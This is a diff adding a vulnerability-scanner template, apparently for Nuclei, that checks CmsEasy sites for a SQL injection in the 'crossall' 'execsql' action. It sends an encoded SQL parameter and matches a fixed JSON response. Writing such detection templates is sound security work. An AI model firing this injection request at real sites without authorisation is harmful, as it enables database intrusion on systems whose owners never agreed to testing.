@@ -1,0 +1,22 @@
+id: cmseasy-crossall-sqli
+info:
+  name: CmsEasy crossall_act - SQL Injection
+  severity: high
+  tags:
+  - cmseasy
+  - sqli
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?case=crossall&act=execsql&sql=WY8gzSfZwW9R5YvyK'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{"123":"123"}'
+  - type: status
+    status:
+    - 200
